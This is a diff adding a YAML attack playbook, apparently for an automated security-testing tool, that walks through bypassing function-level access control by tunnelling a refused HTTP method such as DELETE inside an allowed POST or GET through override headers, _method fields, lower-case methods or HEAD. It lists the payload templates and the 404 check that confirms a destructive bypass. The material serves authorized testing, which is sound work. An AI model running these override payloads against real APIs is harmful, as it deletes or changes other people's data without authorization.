@@ -1,0 +1,130 @@
+schema_version: "1.1.0"
+id: method-override-gate-bypass
+title: "Method override after the gate: an allowed method that routes as a refused one"
+summary: >
+  Many stacks let a client tunnel a method: X-HTTP-Method-Override, X-HTTP-Method,
+  X-Method-Override, a _method query or body field. If the access check (a gateway rule or
+  an early middleware) reads the method BEFORE the override is applied and the router
+  reads it AFTER, a POST or GET carrying "DELETE" passes the check as the harmless method
+  and runs as the privileged one. Also covers HEAD routed to GET handlers and method-case
+  differences between a gateway and the app.
+category: web-appsec
+tags: [access-control, bfla, method-override, middleware-order, api-gateway]
+
+target:
+  kind: api
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies when an action is refused for one HTTP method (DELETE, PUT, PATCH, a GET on an
+    admin path) while the same path accepts another method from you.
+  required_signals:
+    - access_control.function_level.method_restricted
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: session_token
+    type: token
+    external: true
+  - name: gated_route
+    type: string
+    description: The refused method + path, e.g. DELETE /api/projects/{id}.
+  - name: carrier_method
+    type: string
+    description: A method the same path accepts from you (usually POST, sometimes GET).
+
+workflow_start: map-method-gates
+steps:
+  - id: map-method-gates
+    intent: >
+      List paths where one method is refused and another accepted. Note any hint that the
+      app understands overrides: X-HTTP-Method-Override in Access-Control-Allow-Headers or
+      Vary, a framework that ships an override middleware (Express method-override, Rails
+      and Laravel _method, Spring HiddenHttpMethodFilter, ASP.NET), HTML forms with a hidden
+      _method field.
+    impact: read_only
+    consumes: [TARGET_URL, session_token]
+    payloads:
+      - "GET {{TARGET_URL}}/api ; OPTIONS on the path (Allow, Access-Control-Allow-Headers)"
+    captures:
+      - name: gated_route
+        from: derived
+      - name: carrier_method
+        from: derived
+    pivots:
+      on_completion: [baseline-control]
+
+  - id: baseline-control
+    intent: >
+      Send the gated method directly and confirm the refusal (401/403/405 from the gate),
+      and note what the carrier method does on its own so a later effect can be attributed.
+    impact: read_only
+    consumes: [gated_route]
+    success_indicators:
+      - kind: http
+        status: 403
+        match: "the gated method is refused for your role"
+        confidence: high
+    pivots:
+      on_success: [override-variants]
+      on_failure: [done-negative]
+
+  - id: override-variants
+    intent: >
+      Send the CARRIER method with the gated method tunnelled in each supported way, one at
+      a time, on a disposable object first. Then check whether the gated action happened.
+    impact: destructive
+    consumes: [gated_route, carrier_method]
+    payloads:
+      - "POST <path of {{gated_route}}>   X-HTTP-Method-Override: DELETE"
+      - "POST ...   X-HTTP-Method: DELETE   |   X-Method-Override: DELETE"
+      - "POST ...?_method=DELETE   |   form body _method=DELETE   |   JSON {\"_method\":\"DELETE\"}"
+      - "GET instead of POST as the carrier (some override middlewares accept any method)"
+      - "Gateway vs app: lower-case method (delete), HEAD for a gated GET (HEAD routes to GET handlers; no body comes back, so only state-changing GETs matter)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "the gated action took effect (object deleted or changed), verified by a separate read"
+        confidence: high
+        note: >
+          The carrier's own response can look like a success either way. Read the object
+          afterwards: a 404 after a tunnelled DELETE is the proof.
+    pivots:
+      on_success: [verify]
+      on_failure: [done-negative]
+
+  - id: verify
+    intent: >
+      Read the object back (expect 404 after a DELETE, or the changed state) and repeat on
+      a second disposable object.
+    impact: read_only
+    success_indicators:
+      - kind: http
+        status: 404
+        match: "the object is gone or changed although the direct method is refused"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - the access check and the router disagree on the method.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - overrides are not honoured, or the check runs after the override (it sees
+      the tunnelled method).
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/method-override-gate-bypass.lab.mjs
+  date: "2026-12-06"
+
+references:
+  - "OWASP API Security Top 10 2023: API5 Broken Function Level Authorization"
+  - "CWE-863 (Incorrect Authorization), CWE-436 (Interpretation Conflict)"
